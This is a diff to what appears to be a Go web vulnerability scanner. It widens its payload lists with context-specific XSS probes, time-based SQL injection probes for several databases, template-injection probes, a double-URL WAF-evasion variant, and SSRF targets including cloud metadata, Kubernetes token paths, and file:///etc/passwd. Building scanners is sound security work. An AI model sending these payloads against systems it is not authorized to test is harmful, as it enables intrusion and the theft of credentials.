@@ -392,20 +392,30 @@ func xssPayloads(p reflection.ReflectionProfile) []Payload {
 			out = append(out,
 				xssPayload(p, "attr_breakout_single", `' onmouseover=alert(1) x='`, "event_handler_single", 92, 2),
 				xssPayload(p, "attr_focus_single", `' onfocus=alert(1) autofocus='`, "event_handler_single", 90, 2),
+				xssPayload(p, "attr_pointer_single", `' onpointerenter=alert(1) x='`, "event_handler_single", 89, 2),
 				xssPayload(p, "attr_close_single", `'><svg/onload=alert(1)>`, "tag_breakout", 88, 2),
+				xssPayload(p, "attr_close_img_single", `'><img src=x onerror=alert(1)>`, "dom_mutation", 87, 2),
+				xssPayload(p, "attr_close_script_single", `'><script>alert(1)</script>`, "script_breakout", 86, 2),
+				xssPayload(p, "attr_anim_single", `' style="animation-name:x" onanimationstart=alert(1) '`, "event_handler_single", 84, 2),
 			)
 		case strings.Contains(quote, "none"):
 			out = append(out,
 				xssPayload(p, "attr_unquoted_focus", ` onfocus=alert(1) autofocus `, "event_handler", 92, 2),
 				xssPayload(p, "attr_unquoted_over", ` onmouseover=alert(1) `, "event_handler", 90, 2),
+				xssPayload(p, "attr_unquoted_pointer", ` onpointerenter=alert(1) `, "event_handler", 89, 2),
 				xssPayload(p, "attr_unquoted_close", `><svg/onload=alert(1)>`, "tag_breakout", 88, 2),
+				xssPayload(p, "attr_unquoted_img", `><img src=x onerror=alert(1)>`, "dom_mutation", 87, 2),
+				xssPayload(p, "attr_unquoted_script", `><script>alert(1)</script>`, "script_breakout", 85, 2),
 			)
 		default: // double quote or generic
 			out = append(out,
 				xssPayload(p, "attr_breakout", `" onfocus=alert(1) autofocus="`, "event_handler", 92, 2),
+				xssPayload(p, "attr_pointer_double", `" onpointerenter=alert(1) x="`, "event_handler", 90, 2),
 				xssPayload(p, "attr_breakout_single", `' onmouseover=alert(1) x='`, "event_handler_single", 85, 2),
 				xssPayload(p, "attr_close_tag", `"><img src=x onerror=alert(1)>`, "tag_breakout", 88, 2),
 				xssPayload(p, "attr_svg_tag", `"><svg/onload=alert(1)>`, "tag_breakout", 86, 2),
+				xssPayload(p, "attr_script_tag", `"><script>alert(1)</script>`, "script_breakout", 85, 2),
+				xssPayload(p, "attr_anim_double", `" style="animation-name:x" onanimationstart=alert(1) "`, "event_handler", 83, 2),
 			)
 		}
 	case reflection.ContextJavaScript:
@@ -414,51 +424,79 @@ func xssPayloads(p reflection.ReflectionProfile) []Payload {
 			out = append(out,
 				xssPayload(p, "js_template", "${alert(1)}", "js_template_eval", 95, 2),
 				xssPayload(p, "js_template_breakout", "`+alert(1)+`", "js_template_eval", 90, 2),
+				xssPayload(p, "js_template_semicolon", "`;alert(1);//", "js_execution", 89, 2),
 				xssPayload(p, "js_close_script", `</script><svg/onload=alert(1)>`, "script_breakout", 88, 2),
+				xssPayload(p, "js_close_script_tag", `</script><script>alert(1)</script>`, "script_breakout", 86, 2),
 			)
 		case strings.Contains(quote, "single"):
 			out = append(out,
 				xssPayload(p, "js_breakout_single", `';alert(1)//`, "js_execution", 94, 2),
 				xssPayload(p, "js_expr_single", `'-alert(1)-'`, "js_execution", 89, 2),
+				xssPayload(p, "js_backslash_single", `\';alert(1)//`, "js_execution", 87, 2),
+				xssPayload(p, "js_unicode_single", `\u0027;alert(1)//`, "js_execution", 85, 2),
 				xssPayload(p, "js_close_script", `</script><svg/onload=alert(1)>`, "script_breakout", 88, 2),
+				xssPayload(p, "js_close_script_tag", `</script><script>alert(1)</script>`, "script_breakout", 86, 2),
 			)
 		case strings.Contains(quote, "double"):
 			out = append(out,
 				xssPayload(p, "js_breakout_double", `";alert(1)//`, "js_execution_double", 94, 2),
 				xssPayload(p, "js_expr_double", `"-alert(1)-"`, "js_execution_double", 89, 2),
+				xssPayload(p, "js_backslash_double", `\";alert(1)//`, "js_execution_double", 87, 2),
+				xssPayload(p, "js_unicode_double", `\u0022;alert(1)//`, "js_execution_double", 85, 2),
 				xssPayload(p, "js_close_script", `</script><svg/onload=alert(1)>`, "script_breakout", 88, 2),
+				xssPayload(p, "js_close_script_tag", `</script><script>alert(1)</script>`, "script_breakout", 86, 2),
 			)
 		default:
 			out = append(out,
 				xssPayload(p, "js_breakout", `';alert(1)//`, "js_execution", 92, 2),
 				xssPayload(p, "js_breakout_double", `";alert(1)//`, "js_execution_double", 90, 2),
+				xssPayload(p, "js_expr_single", `'-alert(1)-'`, "js_execution", 87, 2),
+				xssPayload(p, "js_expr_double", `"-alert(1)-"`, "js_execution_double", 86, 2),
 				xssPayload(p, "js_template", "${alert(1)}", "js_template_eval", 85, 2),
 				xssPayload(p, "js_close_script", `</script><svg/onload=alert(1)>`, "script_breakout", 88, 2),
+				xssPayload(p, "js_close_script_tag", `</script><script>alert(1)</script>`, "script_breakout", 84, 2),
 			)
 		}
 	case reflection.ContextURL:
 		out = append(out,
 			xssPayload(p, "url_scheme", `javascript:alert(1)`, "url_scheme_execution", 85, 2),
+			xssPayload(p, "url_scheme_comment", `javascript://%0aalert(1)`, "url_scheme_execution", 83, 2),
+			xssPayload(p, "url_scheme_entity", `&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;:alert(1)`, "url_scheme_execution", 81, 2),
+			xssPayload(p, "url_attr_breakout", `"><svg/onload=alert(1)>`, "dom_mutation_svg", 80, 2),
+			xssPayload(p, "url_attr_focus", `" onfocus=alert(1) autofocus="`, "event_handler", 79, 2),
 			xssPayload(p, "url_data", `data:text/html,<script>alert(1)</script>`, "url_data_scheme", 78, 2),
 		)
 	case reflection.ContextJSON:
 		out = append(out,
 			xssPayload(p, "json_break", `","x":"<img src=x onerror=alert(1)>"}`, "json_structure_break", 76, 2),
+			xssPayload(p, "json_svg", `</script><svg/onload=alert(1)>`, "script_breakout", 75, 2),
 			xssPayload(p, "json_script", `</script><script>alert(1)</script>`, "json_script_break", 72, 2),
+			xssPayload(p, "json_unicode_img", `\u003cimg src=x onerror=alert(1)\u003e`, "dom_mutation", 74, 2),
+			xssPayload(p, "json_unicode_script", `\u003cscript\u003ealert(1)\u003c/script\u003e`, "script_breakout", 71, 2),
+			xssPayload(p, "json_js_break", `\"-alert(1)-\"`, "js_execution_double", 70, 2),
 		)
 	case reflection.ContextCSS:
 		out = append(out,
-			xssPayload(p, "css_expression", `</style><svg/onload=alert(1)>`, "style_breakout", 70, 2),
+			xssPayload(p, "css_breakout_svg", `</style><svg/onload=alert(1)>`, "style_breakout", 76, 2),
+			xssPayload(p, "css_breakout_script", `</style><script>alert(1)</script>`, "style_breakout", 74, 2),
+			xssPayload(p, "css_breakout_img", `</style><img src=x onerror=alert(1)>`, "style_breakout", 73, 2),
+			xssPayload(p, "css_attr_break", `" onfocus=alert(1) autofocus="`, "event_handler", 72, 2),
+			xssPayload(p, "css_attr_single", `' onmouseover=alert(1) x='`, "event_handler_single", 71, 2),
+			xssPayload(p, "css_expression", `expression(alert(1))`, "style_breakout", 70, 2),
 		)
 	case reflection.ContextXML:
 		out = append(out,
-			xssPayload(p, "xml_cdata_breakout", `]]><svg/onload=alert(1)>`, "xml_cdata_breakout", 74, 2),
+			xssPayload(p, "xml_cdata_breakout", `]]><svg/onload=alert(1)>`, "xml_cdata_breakout", 76, 2),
+			xssPayload(p, "xml_cdata_script", `]]><script>alert(1)</script>`, "xml_cdata_breakout", 74, 2),
 			xssPayload(p, "xml_tag_breakout", `</x><svg/onload=alert(1)>`, "xml_tag_breakout", 72, 2),
+			xssPayload(p, "xml_xhtml_ns", `<x xmlns="http://www.w3.org/1999/xhtml"><script>alert(1)</script></x>`, "script_breakout", 71, 2),
 		)
 	case reflection.ContextComment:
 		out = append(out,
 			xssPayload(p, "comment_breakout", `--><svg/onload=alert(1)>`, "comment_breakout", 76, 2),
-			xssPayload(p, "comment_script_breakout", `--><script>alert(1)</script>`, "comment_script_breakout", 74, 2),
+			xssPayload(p, "comment_break_html5", `--!><svg/onload=alert(1)>`, "comment_breakout", 75, 2),
+			xssPayload(p, "comment_img_breakout", `--><img src=x onerror=alert(1)>`, "dom_mutation", 74, 2),
+			xssPayload(p, "comment_script_breakout", `--><script>alert(1)</script>`, "comment_script_breakout", 73, 2),
 		)
 	default:
 		// Unknown/XML/comment context — send full polyglot suite (thorough scan).
@@ -471,11 +509,15 @@ func xssHTMLPayloads(p reflection.ReflectionProfile) []Payload {
 	return []Payload{
 		xssPayload(p, "html_img_onerror", `<img src=x onerror=alert(1)>`, "dom_mutation", 92, 2),
 		xssPayload(p, "html_svg_onload", `"><svg/onload=alert(1)>`, "dom_mutation_svg", 90, 2),
+		xssPayload(p, "html_script_break", `</script><svg/onload=alert(1)>`, "script_breakout", 88, 2),
+		xssPayload(p, "html_body_pageshow", `<body onpageshow=alert(1)>`, "dom_mutation", 86, 2),
 		xssPayload(p, "html_details", `<details/open/ontoggle=alert(1)>`, "dom_mutation_details", 84, 2),
-		xssPayload(p, "html_iframe_srcdoc", `<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;">`, "iframe_srcdoc", 80, 2),
+		xssPayload(p, "html_svg_animate", `<svg><animate onbegin=alert(1) attributeName=x>`, "dom_mutation_svg", 83, 2),
 		xssPayload(p, "html_audio_onerror", `<audio src=x onerror=alert(1)>`, "dom_mutation_audio", 82, 2),
 		xssPayload(p, "html_video_source", `<video><source src=x onerror=alert(1)></video>`, "dom_mutation_video", 81, 2),
-		xssPayload(p, "html_math_xlink", `<math><a xlink:href=javascript:alert(1)>x`, "dom_mutation_math", 79, 2),
+		xssPayload(p, "html_iframe_srcdoc", `<iframe srcdoc="&lt;script&gt;alert(1)&lt;/script&gt;">`, "iframe_srcdoc", 80, 2),
+		xssPayload(p, "html_input_focus", `<input onfocus=alert(1) autofocus>`, "event_handler", 79, 2),
+		xssPayload(p, "html_math_xlink", `<math><a xlink:href=javascript:alert(1)>x`, "dom_mutation_math", 78, 2),
 	}
 }
 
@@ -562,6 +604,7 @@ func sqliPayloads(p reflection.ReflectionProfile, tech TechHints) []Payload {
 		out = append(out,
 			sqliPayload(p, "pg_cast_num_error", `' AND (SELECT 1 FROM CAST((SELECT current_user) AS NUMERIC))-- -`, "sql_error", 70, 2),
 			sqliTime(p, "pg_sleep", `'; SELECT pg_sleep(10)-- -`, "timing_postgres"),
+			sqliTime(p, "pg_sleep_numeric", ` AND (SELECT 1 FROM (SELECT pg_sleep(10))a)=1`, "timing_postgres"),
 			sqliTime(p, "pg_sleep_concat", `'||(SELECT pg_sleep(10))-- -`, "timing_postgres_concat"),
 			sqliTime(p, "pg_sleep_and", `' AND (SELECT pg_sleep(10))-- -`, "timing_postgres"),
 			sqliTime(p, "pg_sleep_from", `' AND (SELECT pg_sleep(10) FROM (SELECT 1)a)-- -`, "timing_postgres"),
@@ -571,6 +614,7 @@ func sqliPayloads(p reflection.ReflectionProfile, tech TechHints) []Payload {
 		out = append(out,
 			sqliPayload(p, "mssql_user_convert", `' AND 1=CONVERT(INT, (SELECT user_name()))-- -`, "sql_error_mssql", 70, 2),
 			sqliTime(p, "mssql_waitfor", `'; WAITFOR DELAY '0:0:5'-- -`, "timing_mssql"),
+			sqliTime(p, "mssql_waitfor_numeric", ` WAITFOR DELAY '0:0:5'`, "timing_mssql"),
 			sqliTime(p, "mssql_waitfor_if", `' IF 1=1 WAITFOR DELAY '0:0:5'-- -`, "timing_mssql_if"),
 		)
 	case strings.Contains(db, "oracle"):
@@ -578,17 +622,21 @@ func sqliPayloads(p reflection.ReflectionProfile, tech TechHints) []Payload {
 			sqliPayload(p, "oracle_utl_inaddr", `' AND 1=UTL_INADDR.GET_HOST_NAME((SELECT banner FROM v$version WHERE rownum=1))-- -`, "sql_error_oracle", 70, 2),
 			sqliTime(p, "oracle_sleep", `' AND DBMS_LOCK.SLEEP(5)-- -`, "timing_oracle"),
 			sqliTime(p, "oracle_dbms_pipe", `' AND DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -`, "timing_oracle_pipe"),
+			sqliTime(p, "oracle_pipe_numeric", ` AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)`, "timing_oracle_pipe"),
 		)
 	case strings.Contains(db, "sqlite"):
 		out = append(out,
 			sqliPayload(p, "sqlite_cast_error", `' AND 1=CAST((SELECT sqlite_version()) AS INT)-- -`, "sql_error", 70, 2),
 			sqliTime(p, "sqlite_randomblob", `' AND 1=randomblob(100000000)-- -`, "timing_sqlite"),
+			sqliTime(p, "sqlite_randomblob_numeric", ` AND 1=randomblob(100000000)`, "timing_sqlite"),
 			sqliTime(p, "sqlite_hex_randomblob", `' AND 1=like('ABCDEFG',upper(hex(randomblob(50000000))))-- -`, "timing_sqlite"),
 		)
 	default:
 		out = append(out,
 			sqliTime(p, "generic_sleep", `' AND SLEEP(5)-- -`, "timing_generic"),
+			sqliTime(p, "generic_sleep_numeric", ` AND SLEEP(5)`, "timing_generic"),
 			sqliTime(p, "generic_pg_sleep", `'; SELECT pg_sleep(10)-- -`, "timing_postgres"),
+			sqliTime(p, "generic_pg_sleep_numeric", ` AND (SELECT 1 FROM (SELECT pg_sleep(10))a)=1`, "timing_postgres"),
 			sqliTime(p, "generic_pg_sleep_concat", `'||(SELECT pg_sleep(10))-- -`, "timing_postgres_concat"),
 			sqliTime(p, "generic_waitfor", `'; WAITFOR DELAY '0:0:5'-- -`, "timing_mssql"),
 		)
@@ -626,6 +674,12 @@ func sstiPayloads(p reflection.ReflectionProfile, tech TechHints) []Payload {
 		addEngine("jinja2_parenthesized", `{{(17*19)}}`, "ssti_eval_jinja", 70)
 		addEngine("jinja2_str_multiply", `{{7*'7'}}`, "ssti_eval_jinja", 68)
 		addEngine("jinja2_statement", `{% print 23*29 %}`, "ssti_eval_jinja", 66)
+	case strings.Contains(fw, "mako"):
+		addEngine("mako", `${17*19}`, "ssti_eval_mako", 74)
+		addEngine("mako_scriptlet", `<% x=23*29 %>${x}`, "ssti_eval_mako", 70)
+	case strings.Contains(fw, "tornado") || strings.Contains(fw, "pebble"):
+		addEngine("tornado_pebble", `{{17*19}}`, "ssti_eval_template", 74)
+		addEngine("tornado_pebble_set", `{% set x=23*29 %}{{x}}`, "ssti_eval_template", 70)
 	case strings.Contains(fw, "twig") || strings.Contains(fw, "symfony"):
 		addEngine("twig", `{{17*19}}`, "ssti_eval_twig", 74)
 		addEngine("twig_parenthesized", `{{(23*29)}}`, "ssti_eval_twig", 69)
@@ -634,21 +688,21 @@ func sstiPayloads(p reflection.ReflectionProfile, tech TechHints) []Payload {
 		addEngine("freemarker", `${17*19}`, "ssti_eval_freemarker", 74)
 		addEngine("freemarker_assign", `<#assign x=23*29>${x}`, "ssti_eval_freemarker", 68)
 	case strings.Contains(fw, "velocity"):
-		addEngine("velocity", `#set($x=6*6)$x`, "ssti_eval_velocity", 72)
+		addEngine("velocity", `#set($x=11*13)$x`, "ssti_eval_velocity", 72)
 	case strings.Contains(fw, "spring") || strings.Contains(fw, "thymeleaf"):
-		addEngine("spel", `${3*3}`, "ssti_eval_spel", 72)
+		addEngine("spel", `${11*13}`, "ssti_eval_spel", 72)
 		addEngine("thymeleaf", `[[${11*11}]]`, "ssti_eval_thymeleaf", 70)
-		addEngine("thymeleaf_expr", `[(7*7)]`, "ssti_eval_thymeleaf", 68)
+		addEngine("thymeleaf_expr", `[(13*17)]`, "ssti_eval_thymeleaf", 68)
 	case strings.Contains(fw, "smarty"):
-		addEngine("smarty", `{4*4}`, "ssti_eval_smarty", 72)
-		addEngine("smarty_math", `{math equation="x*y" x=7 y=7}`, "ssti_eval_smarty", 68)
+		addEngine("smarty", `{11*13}`, "ssti_eval_smarty", 72)
+		addEngine("smarty_math", `{math equation="x*y" x=11 y=13}`, "ssti_eval_smarty", 68)
 	case strings.Contains(fw, "handlebars") || strings.Contains(fw, "express") || strings.Contains(lang, "node") || strings.Contains(lang, "javascript"):
 		addEngine("handlebars", `{{#with "s" as |x|}}{{/with}}`, "ssti_handlebars", 60)
-		addEngine("erb_like", `<%= 5*5 %>`, "ssti_eval_erb", 66)
-		addEngine("pug_jade", `#{7*7}`, "ssti_eval_pug", 68)
-		addEngine("nunjucks", `{{range(1,2)}}`, "ssti_eval_nunjucks", 62)
+		addEngine("erb_like", `<%= 11*13 %>`, "ssti_eval_erb", 66)
+		addEngine("pug_jade", `#{17*19}`, "ssti_eval_pug", 68)
+		addEngine("nunjucks", `{{range(11,13)}}`, "ssti_eval_nunjucks", 62)
 	case strings.Contains(fw, "rails") || strings.Contains(lang, "ruby"):
-		addEngine("erb", `<%= 5*5 %>`, "ssti_eval_erb", 72)
+		addEngine("erb", `<%= 11*13 %>`, "ssti_eval_erb", 72)
 		addEngine("slim", `#{12*12}`, "ssti_eval_slim", 64)
 	case strings.Contains(fw, "razor") || strings.Contains(lang, "asp") || strings.Contains(lang, ".net"):
 		addEngine("razor", `@(11*13)`, "ssti_eval_razor", 72)
@@ -867,6 +921,7 @@ func wafVariantsForPayload(value, family, vendor string, ctx reflection.ContextT
 		}
 		add(applyWAFTechnique(value, "selective_url"), "selective_url")
 		add(applyWAFTechnique(value, "url"), "url")
+		add(applyWAFTechnique(value, "double_url"), "double_url")
 	case "xss", "ssti":
 		// Context-aware mutations:
 		// In JSON context, HTML entities break JSON parser syntax; use Unicode escapes instead.
@@ -1253,8 +1308,30 @@ func applyProfileCompatibility(payloads []Payload, profile reflection.Reflection
 		if strings.TrimSpace(p.Value) == "" {
 			continue
 		}
-		if p.IsControl || p.IsNegativeControl || len(blocked) == 0 || !containsBlockedToken(p.Value, blocked) {
+		if p.IsControl || p.IsNegativeControl || len(blocked) == 0 {
 			out = append(out, p)
+			continue
+		}
+		// HTML output escaping (e.g. ' -> &#39; or " -> &quot;) reflects HTML
+		// context filtering and does not neutralize SQLi, SSTI, NoSQLi, or shell
+		// payloads executed server-side. Still enforce HTML angle-bracket filters
+		// and XSS character restrictions accurately.
+		relevantBlocked := blocked
+		if p.Family != "xss" {
+			relevantBlocked = angleBracketTokens(blocked)
+		}
+		if len(relevantBlocked) == 0 || !containsBlockedToken(p.Value, relevantBlocked) {
+			out = append(out, p)
+		}
+	}
+	return out
+}
+
+func angleBracketTokens(blocked []string) []string {
+	var out []string
+	for _, tok := range blocked {
+		if tok == "<" || tok == ">" {
+			out = append(out, tok)
 		}
 	}
 	return out
@@ -1852,6 +1929,11 @@ func ssrfPayloads(oastURL string) []Payload {
 		{"aws_metadata_ipv4_mapped", "http://[::ffff:169.254.169.254]/latest/meta-data/", "aws_metadata", 83},
 		{"aws_metadata_trailing_dot", "http://169.254.169.254./latest/meta-data/", "aws_metadata", 82},
 		{"aws_imds_v2_token", "http://169.254.169.254/latest/api/token", "aws_metadata", 82},
+		{"aws_ipv6_imds", "http://[fd00:ec2::254]/latest/meta-data/", "aws_metadata", 81},
+		{"openstack_metadata", "http://169.254.169.254/openstack/latest/meta_data.json", "openstack_metadata", 79},
+		{"url_userinfo_confusion_imds", "http://example.com@169.254.169.254/latest/meta-data/", "aws_metadata", 79},
+		{"url_fragment_confusion_imds", "http://169.254.169.254#@example.com/latest/meta-data/", "aws_metadata", 75},
+		{"url_userinfo_confusion_local", "http://example.com@127.0.0.1/", "internal_ip", 76},
 		{"gcp_metadata", "http://metadata.google.internal/computeMetadata/v1/", "gcp_metadata", 82},
 		{"gcp_token", "http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token", "gcp_metadata", 82},
 		{"azure_metadata", "http://169.254.169.254/metadata/instance?api-version=2021-02-01", "azure_metadata", 82},
@@ -1863,6 +1945,9 @@ func ssrfPayloads(oastURL string) []Payload {
 		{"packet_metadata", "http://metadata.packet.net/metadata", "packet_metadata", 79},
 		{"kubernetes_internal_secrets", "https://kubernetes.default.svc/api/v1/namespaces/default/secrets", "internal_ip", 79},
 		{"kubernetes_service_token", "file:///var/run/secrets/kubernetes.io/serviceaccount/token", "internal_ip", 79},
+		{"file_scheme_passwd", "file:///etc/passwd", "internal_ip", 76},
+		{"file_scheme_win_ini", "file:///c:/windows/win.ini", "internal_ip", 75},
+		{"netdoc_scheme_passwd", "netdoc:///etc/passwd", "internal_ip", 73},
 		{"docker_api", "http://127.0.0.1:2375/version", "internal_ip", 76},
 		{"consul_api", "http://127.0.0.1:8500/v1/agent/self", "internal_ip", 76},
 		{"protocol_smuggling_redis", "gopher://127.0.0.1:6379/_PING%0d%0a", "protocol_smuggling", 70},
@@ -1916,11 +2001,8 @@ func nosqlPayloadValue(probe nosql.Probe, parameter string) string {
 		return probe.Value
 	}
 	if probe.Mode == "bracket_query" {
-		op := "$ne"
-		if probe.Name == "bracket_gt" {
-			op = "$gt"
-		}
-		return parameter + "[" + op + "]=akca"
+		op, val := nosql.BracketOperator(probe.Name)
+		return parameter + "[" + op + "]=" + val
 	}
 	return probe.Name
 }
